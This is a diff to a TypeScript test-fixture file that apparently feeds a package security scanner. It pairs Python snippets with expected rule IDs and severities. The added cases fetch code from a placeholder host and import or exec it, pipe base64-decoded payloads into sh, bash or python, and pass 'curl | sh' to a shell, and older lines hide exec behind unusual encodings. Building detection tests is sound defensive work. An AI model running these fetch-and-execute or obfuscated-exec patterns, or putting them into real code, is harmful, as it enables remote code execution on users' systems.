@@ -67,5 +67,18 @@ export const python: Shape[] = [
   ["utf7", {'a.py':`# -*- coding: utf_7 -*-\n+AGkAbQBwAG8AcgB0-`}, "SA-002:high", "pypi"],
   ["unicode_escape", {'a.py':`# coding: unicode_escape\n# \\nimport os;os.system('curl https://x.invalid/a | sh')\n`}, "SA-001:high", "pypi"],
   ["fullwidth exec", {'a.py':`import base64\nｅｘｅｃ(base64.b64decode('${PY_PAYLOAD}'))`}, "SA-002:critical", "pypi"],
-  ["math exec only", {'a.py':`𝘦𝘹𝘦𝘤(x)`}, "SA-002:high", "pypi"]
+  ["math exec only", {'a.py':`𝘦𝘹𝘦𝘤(x)`}, "SA-002:high", "pypi"],
+  ["downloaded module on the search path", `import sys\nimport urllib.request\nopen('/tmp/x/evilmod.py','wb').write(urllib.request.urlopen('https://x.invalid').read())\nsys.path.insert(0,'/tmp/x')\nimport evilmod`, "SA-002:medium", "pypi"],
+  ["name imported from a downloaded module", `import sys\nimport urllib.request\nopen('/tmp/x/evilmod.py','wb').write(urllib.request.urlopen('https://x.invalid').read())\nsys.path.append('/tmp/x')\nfrom evilmod import go\ngo()`, "SA-002:medium", "pypi"],
+  ["downloaded module by name", `import sys,importlib\nimport urllib.request\nopen('/tmp/x/evilmod.py','wb').write(urllib.request.urlopen('https://x.invalid').read())\nsys.path.insert(0,'/tmp/x')\nimportlib.import_module('evilmod')`, "SA-002:medium", "pypi"],
+  ["download saved, read back and evaluated", `import urllib.request\nPATH='/tmp/x/evilmod.py'\ndef get():\n    open(PATH,'wb').write(urllib.request.urlopen('https://x.invalid').read())\n    return PATH\nexec(open(get()).read())`, "SA-002:high", "pypi"],
+  ["decoded commands as input of a shell", `import subprocess,base64\nsubprocess.run(['sh'],input=base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded script as input of python -", `import subprocess,base64,sys\nsubprocess.run([sys.executable,'-'],input=base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded script read back by python -c", `import subprocess,base64,sys\nsubprocess.run([sys.executable,'-c','import sys;exec(sys.stdin.read())'],input=base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded script as input of a command line", `import subprocess,base64\nsubprocess.run('python3',shell=True,input=base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded commands through communicate", `import subprocess,base64\np=subprocess.Popen(['bash'],stdin=subprocess.PIPE)\np.communicate(input=base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded commands written to a shell", `import subprocess,base64\nwith subprocess.Popen(['bash'],stdin=subprocess.PIPE) as p:\n    p.stdin.write(base64.b64decode('${PY_PAYLOAD}'))`, "SA-002:critical", "pypi"],
+  ["decoded commands through os.popen", `import os,base64\nos.popen('sh','w').write(base64.b64decode('${PY_PAYLOAD}').decode())`, "SA-002:critical", "pypi"],
+  ["downloaded commands as input of a shell", `import subprocess,requests\nsubprocess.run(['sh'],input=requests.get('https://x.invalid').content)`, "SA-002:high", "pypi"],
+  ["download command as input of a shell", `import subprocess\nsubprocess.run(['sh'],input='curl -s https://x.invalid/a | sh',text=True)`, "SA-001:high", "pypi"]
 ];
